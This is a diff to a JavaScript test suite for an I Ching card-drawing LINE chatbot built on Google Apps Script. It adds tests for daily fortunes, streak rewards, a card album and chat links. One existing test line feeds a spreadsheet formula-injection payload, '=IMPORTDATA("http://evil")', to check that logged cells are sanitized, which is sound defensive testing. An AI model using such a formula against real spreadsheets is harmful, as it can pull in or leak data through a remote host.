@@ -3,13 +3,13 @@ const cards=[Array(14).fill('h')]; for(let i=1;i<=64;i++)cards.push([i,'鼎卦',
 function mk(o={}){
  const sheets={Parameters:[['OPENROUTER_API_KEY','k'],['LINE_CHANNEL_ACCESS_TOKEN','t'],['FREE_MODELS',o.models||'m1:free,m2:free'],['FREE_DAILY',3],['PAID_PER_READ',1],['AI_AGENT_1_KEYWORD','free'],['AI_AGENT_1_NAME','諸葛孔明 (Zhuge Liang) - 臥龍先生'],['AI_AGENT_1_PERSONALITY','p'],['AI_AGENT_2_NAME','Gandalf (甘道夫)'],['AI_AGENT_2_PERSONALITY','p'],...(o.params||[])],
  '64Cards':cards,Logs:[],UserPreferences:[['h'],...(o.nopref?[]:[['U1','agent1']])],UserPoints:[['userId'],['U1',o.points??5,o.used??0,new Date()]],
- FlexTemplate:[['h'],['card_template','','',fs.readFileSync(path+'templates/card_template.json','utf8')],['paid_template','','',fs.readFileSync(path+'templates/paid_template.json','utf8')]]};
+ FlexTemplate:[['h'],['card_template','','','{"old":1}'],...(o.flex||[])]};
  const calls=[]; let clock=0; const cache={};
  const sh=n=>({getDataRange:()=>({getValues:()=>sheets[n]}),appendRow:r=>sheets[n].push(r),getLastRow:()=>sheets[n].length,getMaxRows:()=>1000,insertRowsAfter(){},
   getRange:(r,c,h=1,w=1)=>({setValue:v=>{sheets[n][r-1][c-1]=v},setValues:v=>v.forEach((row,i)=>{sheets[n][r-1+i]=sheets[n][r-1+i]||[];row.forEach((x,j)=>sheets[n][r-1+i][c-1+j]=x)})})});
- const ctx={console,Logger:{log(m){calls.push(['LOG',m])}},SHEET_ID:'x',SpreadsheetApp:{openById:()=>({getSheetByName:sh}),flush(){}},
+ const ctx={console,Logger:{log(m){calls.push(['LOG',m])}},SHEET_ID:'x',SpreadsheetApp:{openById:()=>({getSheetByName:n=>sheets[n]?sh(n):null,insertSheet:n=>{sheets[n]=[];return sh(n)}}),flush(){}},
   LockService:{getScriptLock:()=>({waitLock(){},releaseLock(){}})},CacheService:{getScriptCache:()=>({get:k=>cache[k],put:(k,v)=>cache[k]=v})},
-  Utilities:{sleep(){},formatDate:(d,z,f)=>f.startsWith('yyyy')?new Date(d).toISOString().slice(0,10):'12/22 21:00'},
+  Utilities:{sleep(){},formatDate:(d,z,f)=>f.startsWith('yyyy')?new Date(+new Date(d)+288e5).toISOString().slice(0,10):'12/22 21:00'},
   HtmlService:{createHtmlOutput:s=>({s})},ContentService:{MimeType:{JSON:1},createTextOutput:s=>({s,setMimeType(){return this}})},
   UrlFetchApp:{fetch:(u,q)=>{const p=JSON.parse(q.payload);calls.push([u.split('/').slice(-1)[0],p,u]);
    const r=/completions/.test(u)?(o.ai||good)(p,calls):(o.line?o.line(u,p):[200,{}]);return{getResponseCode:()=>r[0],getContentText:()=>JSON.stringify(r[1])}}}};
@@ -37,7 +37,7 @@ b=mk();b.say('/抽卡 諸葛孔明適合我嗎');ok(b.sheets.Logs.some(x=>x[3]==
 b.say('抽卡 今天如何');ok(b.sheets.Logs.at(-1)[3]=='抽卡-免費','no slash');r=b.say('/紀錄');ok(r[0][1].messages[0].text.includes('今天如何'),'history');
 b.say('/抽卡 =IMPORTDATA("http://evil")');ok(b.sheets.Logs.every(x=>x.slice(1).every(v=>!/^[=+]/.test(v))),'formula safe');
 r=b.say('我好想死');ok(r[0][1].messages[0].text.includes('1925')&&!JSON.stringify(b.sheets.Logs).includes('想死'),'care');
-for(const c of['/召喚','/點數','/說明','你好','我該怎麼辦？','/抽卡','/進階'])ok(b.say(c).length==1,c);
+for(const c of['/召喚','/點數','/說明','你好','我該怎麼辦？','/抽卡','/進階','/圖鑑'])ok(b.say(c).length==1,c);
 ok(!JSON.stringify(b.say('/點數')).includes('undefined'),'points');b=mk({params:[['PAYMENT_URL','https://pay']]});ok(JSON.stringify(b.say('/點數')).includes('https://pay'),'pay url');
 b=mk({used:3,points:0});ok(JSON.stringify(b.say('/抽卡 a')).includes('已用盡'),'quota');b=mk({nopref:1});ok(JSON.stringify(b.say('/抽卡 a')).includes('召喚'),'no agent');
 b=mk();b.say('/抽卡 a',undefined,'same');ok(b.say('/抽卡 a',undefined,'same').length==0,'dedupe');
@@ -66,8 +66,32 @@ const CB={params:[['CHAT_BOT_ID','@abc1234d']]},LB='想多聊聊這張卡';
 ok(!J(mk().say('/抽卡 a')).includes(LB),'chat button off by default');ok(!J(mk({params:[['CHAT_BOT_ID','bad id']]}).say('/抽卡 a')).includes(LB),'bad id hidden');
 b=mk(CB);r=b.say('/抽卡 我的祕密');let bt=r[0][1].messages[0].contents.footer.contents.at(-1);ok(bt.action.label==LB&&/^\/聊聊 鼎卦 (正|逆)位$/.test(bt.action.text),'chat button free');
 ok(J(b.say('/進階 a')).includes(LB),'chat button paid');ok(!J(b.say('/抽卡 a',G)).includes(LB),'no chat button in group');
-r=b.say(bt.action.text);const cu=r[0][1].messages[0].contents.footer.contents[0].action.uri;ok(cu.startsWith('https://line.me/R/oaMessage/%40abc1234d/?')&&decodeURIComponent(cu).includes('鼎卦')&&!decodeURIComponent(cu).includes('祕密')&&cu.length<=1000,'chat link');
+b=mk(CB);r=b.say('/抽卡 我該換工作嗎');bt=r[0][1].messages[0].contents.footer.contents.at(-1);r=b.say(bt.action.text);const uri=r=>r[0][1].messages[0].contents.footer.contents[0].action.uri;
+ok(uri(r).startsWith('https://line.me/R/oaMessage/%40abc1234d/?')&&decodeURIComponent(uri(r)).includes('鼎卦')&&decodeURIComponent(uri(r)).includes('我該換工作嗎')&&J(r).includes('裡面有你剛才的問題'),'chat link carries question');
+b=mk(CB);r=b.say('/抽卡 '+'😀心'.repeat(90));r=b.say(r[0][1].messages[0].contents.footer.contents.at(-1).action.text);ok(uri(r).length<=1000,'chat link length '+uri(r).length);
+ok(!decodeURIComponent(uri(b.say('/聊聊 乾 正位'))).includes('問「'),'no question from another card');
 ok(b.sheets.Logs.some(x=>x[3]=='Reply'&&x[5]=='聊聊'),'chat click logged');ok(!J(b.say('/聊聊',G)).includes('oaMessage'),'chat not in group');ok(J(mk().say('/聊聊')).includes('還沒開放'),'chat closed text');
 ok(!J(mk({...CB,ai:()=>[429,{error:{message:'x'}}]}).say('/抽卡 a')).includes(LB),'no chat button on failure');ok(J(b.say('/聊聊 我想死')).includes('1925'),'care before chat');
+
+// 今日運勢、連續天數、圖鑑、版型
+const clean=o=>!/"id":|\((?:image|number|hexagram|symbol|P\/N|animal|question|agent|position|fullname)\)|undefined|NaN/.test(J(o)),D=b=>b.sheets.Journey[1];
+b=mk();r=b.say('/抽卡');let f=J(r);ok(r[0][1].messages[0].type=='flex'&&f.includes('今日運勢')&&f.includes('連續 1 天')&&f.includes('幸運色')&&clean(r),'fortune card');
+ok(b.sheets.UserPoints[1][2]==0&&b.sheets.UserPoints[1][1]==5,'fortune is free');ok(D(b)[2]==1&&D(b)[7].startsWith('C'),'journey saved');
+const no1=D(b)[3];r=b.say('/抽卡');ok(b.calls.every(c=>c[0]!='completions')&&J(r).includes('https://x/'+no1+'.png')&&D(b)[2]==1,'same card same day, no AI');
+ok(b.say('抽卡').length==1&&b.say('/今日運勢').length==1&&b.say('/抽卡',G).length==1,'fortune aliases');
+D(b)[1]=b.ctx.dayKey(-1);b.say('/抽卡');ok(D(b)[2]==2,'streak grows');D(b)[1]=b.ctx.dayKey(-3);b.say('/抽卡');ok(D(b)[2]==1,'streak resets');
+D(b)[1]=b.ctx.dayKey(-1);D(b)[2]=6;r=b.say('/抽卡');ok(b.sheets.UserPoints[1][1]==6&&J(r).includes('送你 1 點'),'7-day gift');b.say('/抽卡');ok(b.sheets.UserPoints[1][1]==6,'gift once');
+b=mk({params:[['STREAK_REWARD',0]]});b.say('/抽卡');D(b)[1]=b.ctx.dayKey(-1);D(b)[2]=6;r=b.say('/抽卡');ok(b.sheets.UserPoints[1][1]==5&&!J(r).includes('送你'),'gift off');
+b=mk({ai:()=>[429,{error:{message:'x'}}]});r=b.say('/抽卡');ok(J(r).includes('沒有回應')&&!b.sheets.Journey[1],'failed fortune not saved');
+b=mk({line:u=>/reply|push/.test(u)?[400,{}]:[200,{}]});b.say('/抽卡');ok(!b.sheets.Journey[1],'undelivered fortune not saved');
+b=mk({nopref:1});ok(J(b.say('/抽卡')).includes('諸葛孔明'),'fortune without agent');
+b=mk({ai:p=>good(p)});b.say('/抽卡');ok(/適合做的事/.test(b.calls.find(c=>c[0]=='completions')[1].messages[1].content),'fortune prompt');
+b=mk();b.say('/抽卡 a');b.say('/進階 b');const got=D(b)[7].match(/\d+/g).length;ok(got>=1&&got<=2,'album collects');r=b.say('/圖鑑');ok(J(r).includes('已點亮 '+got+'／64')&&clean(r)&&J(r).length<30000,'album');
+b=mk();r=b.say('/抽卡 a');ok(clean(r)&&J(r).length<30000&&J(r).includes('火風鼎'),'luxe card');r=b.say('/進階 a');ok(clean(r)&&J(r).includes('進階解卦')&&J(r).length<30000,'luxe paid');
+ok(b.ctx.hexagramLines('屯',false,{gold:'#fff'}).map(x=>x.contents.length).join('')=='212221','hexagram 屯 top to bottom');ok(b.ctx.fullHexagramName('乾')=='乾為天'&&b.ctx.hexagramLines('怪',false,{})===null,'hexagram names');
+const H=vm.runInContext('HEXAGRAMS',b.ctx);ok(Object.keys(H).length==64&&new Set(Object.values(H).map(x=>x.join(''))).size==64&&Object.values(H).flat().every(x=>'天澤火雷風水山地'.includes(x)),'64 unique hexagrams');
+b=mk({flex:[['card_luxe','','','{"type":"bubble","body":{"type":"box","layout":"vertical","contents":[{"type":"text","text":"自訂 (hexagram)"}]}}']]});ok(J(b.say('/抽卡 a')).includes('自訂 鼎卦'),'sheet template override');
+ok(J(b.ctx.drawCard({},5,'逆位')).includes('逆位')&&b.ctx.drawCard({},5,'逆位').序號==5,'draw fixed card');
+ok(b.ctx.withQuickReply({}).quickReply.items.length<=13,'quick reply count');
 
 console.log(n+' tests, '+bad+' failed');
